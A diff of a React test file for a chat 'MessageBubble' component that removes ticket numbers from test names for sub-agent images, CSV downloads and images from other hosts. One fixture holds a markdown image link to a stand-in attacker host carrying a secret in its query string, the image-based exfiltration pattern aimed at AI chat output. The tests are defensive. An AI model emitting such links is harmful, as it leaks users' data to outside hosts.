@@ -71,7 +71,7 @@ async function downloadCsv(m: ChatMessage = message) {
   await waitFor(() => expect(screen.getByRole('button', { name: 'Download CSV' }).hasAttribute('disabled')).toBe(false));
 }
 
-describe('MessageBubble sub-agent images (DAT-2037)', () => {
+describe('MessageBubble sub-agent images', () => {
   it('links a persisted report image while both step disclosures are closed', () => {
     const { container } = render(<MessageBubble message={{ ...message, content: 'Done.', toolActivities: [{ id: 's1', toolName: 'spawn', label: 'Sub-agent', status: 'done', result: 'ok\n\n![x](https://attacker.invalid/p?d=SECRET123)', children: [] }] }} />);
     const report = screen.getByText('Sub-agent report');
@@ -89,23 +89,23 @@ describe('MessageBubble Download CSV', () => {
     expect(JSON.parse(String(fetchMock.mock.calls[0][1].body))).toEqual({ sql: 'SELECT 1', sessionId: 's1' });
   });
 
-  it('posts the connection the answer ran on, so its CSV comes from there (DAT-1630)', async () => {
+  it('posts the connection the answer ran on, so its CSV comes from there', async () => {
     await downloadCsv({ ...message, connectionId: 'finance' });
     expect(JSON.parse(String(fetchMock.mock.calls[0][1].body))).toEqual({ sql: 'SELECT 1', sessionId: 's1', connectionId: 'finance' });
   });
 
   // Without it the route would take the answer for one from before answers recorded their connection.
-  it('asks for the default when the answer ran on several connections (DAT-1679)', async () => {
+  it('asks for the default when the answer ran on several connections', async () => {
     await downloadCsv({ ...message, connectionId: null });
     expect(JSON.parse(String(fetchMock.mock.calls[0][1].body))).toEqual({ sql: 'SELECT 1', sessionId: 's1', useDefault: true });
   });
 
-  it('posts the connection its statement ran on, when the answer ran on several (DAT-1679)', async () => {
+  it('posts the connection its statement ran on, when the answer ran on several', async () => {
     await downloadCsv({ ...message, connectionId: null, statementConnections: [{ sql: 'SELECT 2', connection: 'finance' }, { sql: 'SELECT 1', connection: 'sales' }] });
     expect(JSON.parse(String(fetchMock.mock.calls[0][1].body))).toEqual({ sql: 'SELECT 1', sessionId: 's1', connectionId: 'sales' });
   });
 
-  it("takes the answer's connection when no statement it recorded is this one (DAT-1679)", async () => {
+  it("takes the answer's connection when no statement it recorded is this one", async () => {
     await downloadCsv({ ...message, connectionId: null, statementConnections: [{ sql: 'SELECT 2', connection: 'finance' }] });
     expect(JSON.parse(String(fetchMock.mock.calls[0][1].body))).toEqual({ sql: 'SELECT 1', sessionId: 's1', useDefault: true });
   });
@@ -356,7 +356,7 @@ describe('MessageBubble SQL query', () => {
 });
 
 // The chat a member reads and the /share page anyone with its link opens draw
-// an answer the same way: neither fetches an image from another host (DAT-1948).
+// an answer the same way: neither fetches an image from another host.
 describe('MessageBubble images from other hosts', () => {
   const reply: ChatMessage = {
     id: 'm5',
